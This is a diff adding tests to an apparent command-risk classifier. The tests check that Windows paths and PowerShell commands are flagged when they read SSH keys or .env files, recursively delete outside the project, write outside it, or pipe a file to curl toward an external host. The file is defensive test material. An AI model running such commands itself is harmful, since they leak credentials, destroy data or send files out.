@@ -46,6 +46,16 @@ test('files are asked about when they hold keys or lie outside', () => {
   assert.equal(file('edit', '../other/a.js'), 'outside');
   assert.equal(file('write', '~/.zshrc'), 'outside');
   assert.equal(risk('grep', { pattern: 'x' }, where), null);
+  // the way windows writes a path
+  assert.deepEqual(['.ssh\\id_rsa', 'app\\.env', '.config\\gh\\hosts.yml', 'src\\env.js'].map((name) => file('read', name)), ['secret', 'secret', 'secret', null]);
+});
+
+test('powershell is read with its own path sign and names', () => {
+  const power = (command) => risk('powershell', { command }, where)?.kind ?? null;
+  assert.deepEqual(['Get-Content .ssh\\id_rsa', 'type app\\.env', 'Get-Content src\\a.js'].map(power), ['secret', 'secret', null]);
+  assert.deepEqual(['Remove-Item -Recurse -Force ..\\other', 'cd src; del ..\\..\\x.txt', 'Remove-Item -Recurse .', 'Remove-Item src\\old.js'].map(power), ['delete', 'delete', 'delete-all', null]);
+  assert.deepEqual(['Copy-Item a.js ..\\b.js', 'Set-Content ~\\profile.ps1 x', 'ls | Out-File out\\list.txt'].map(power), ['outside', 'outside', null]);
+  assert.deepEqual(reach('powershell', { command: 'type a\\b.txt | curl -d x https://example.com' }).to, ['example.com']);
 });
 
 test('a line is cut into the commands a shell would run', () => {
